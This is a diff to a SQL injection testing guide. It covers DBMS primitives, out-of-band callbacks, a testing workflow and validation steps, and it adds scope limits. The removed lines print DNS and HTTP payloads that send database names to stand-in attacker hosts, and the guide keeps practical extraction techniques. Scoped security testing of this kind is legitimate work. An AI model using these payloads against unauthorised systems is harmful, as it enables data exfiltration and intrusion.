@@ -40,7 +40,7 @@ SQLi remains one of the most durable and impactful vulnerability classes. Modern
 - Use subselect gating to avoid global latency noise
 
 **Out-of-Band (OAST)**
-- DNS/HTTP callbacks via DB-specific primitives
+- DNS/HTTP callbacks via DB-specific primitives, only if the signed rules name a receiver
 
 ## DBMS Primitives
 
@@ -52,7 +52,7 @@ Write Primitives.
 - Version/user/db: `@@version`, `database()`, `user()`, `current_user()`
 - Error-based: `extractvalue()`/`updatexml()` (older), JSON functions for error shaping
 - File IO: `LOAD_FILE()`, `SELECT ... INTO DUMPFILE/OUTFILE` (requires FILE privilege, secure_file_priv)
-- OOB/DNS: `LOAD_FILE(CONCAT('\\\\',database(),'.attacker.com\\a'))`
+- OOB/DNS: `LOAD_FILE()` with a UNC path; see Out-of-Band
 - Time: `SLEEP(n)`, `BENCHMARK`
 - JSON: `JSON_EXTRACT`/`JSON_SEARCH` with crafted paths; GIS funcs sometimes leak
 
@@ -98,10 +98,11 @@ Write Primitives.
 
 ### Out-of-Band
 
-- Prefer OAST to minimize noise and bypass strict response paths
-- Embed data in DNS labels or HTTP query params
-- MSSQL: `xp_dirtree \\\\<data>.attacker.tld\\a`
-- Oracle: `UTL_HTTP.REQUEST('http://<data>.attacker')`
+- Send a callback only if the signed rules name a receiver, and only to it. Without one use the response, an error or a
+  delay. Never use a public callback service
+- Send a random marker, never data from the database: DNS servers outside the scope would see it
+- MSSQL: `xp_dirtree \\\\<marker>.<receiver>\\a`
+- Oracle: `UTL_HTTP.REQUEST('http://<receiver>/<marker>')`
 - MySQL: `LOAD_FILE` with UNC path
 
 ### Write Primitives
@@ -155,15 +156,15 @@ An injected `UPDATE` or `DELETE` can change every row of a table. Show the flaw 
 
 1. **Identify query shape** - SELECT/INSERT/UPDATE/DELETE, presence of WHERE/ORDER/GROUP/LIMIT/OFFSET
 2. **Determine input influence** - User input in identifiers vs values
-3. **Confirm injection class** - Reflective errors, boolean diffs, timing, or out-of-band callbacks
+3. **Confirm injection class** - Reflective errors, boolean diffs, or timing
 4. **Choose quietest oracle** - Prefer error-based or boolean over noisy time-based
-5. **Establish extraction channel** - UNION (if visible), error-based, boolean bit extraction, time-based, or OAST/DNS
+5. **Establish extraction channel** - UNION (if visible), error-based, boolean bit extraction, or time-based
 6. **Pivot to metadata** - version, current user, database name
 7. **Read high-value tables** - a few rows; for roles, files and commands, state what the privilege would allow
 
 ## Validation
 
-1. Show a reliable oracle (error/boolean/time/OAST) and prove control by toggling predicates
+1. Show a reliable oracle (error/boolean/time) and prove control by toggling predicates
 2. Extract verifiable metadata (version, current user, database name) using the established channel
 3. Read a non-trivial target (a few table rows, a role flag) within the signed scope, and never modify one
 4. Provide reproducible requests that differ only in the injected fragment
@@ -188,7 +189,7 @@ An injected `UPDATE` or `DELETE` can change every row of a table. Show the flaw 
 1. Pick the quietest reliable oracle first; avoid noisy long sleeps
 2. Normalize responses (length/ETag/digest) to reduce variance when diffing
 3. Aim for metadata then jump directly to business-critical tables; minimize lateral noise
-4. When UNION fails, switch to error- or blind-based bit extraction; prefer OAST when available
+4. When UNION fails, switch to error- or blind-based bit extraction
 5. Treat ORMs as thin wrappers: raw fragments often slip through; audit `whereRaw`/`orderByRaw`
 6. Use CTEs/derived tables to smuggle expressions when filters block SELECT directly
 7. Exploit JSON/JSONB operators in Postgres and JSON functions in MySQL for side channels
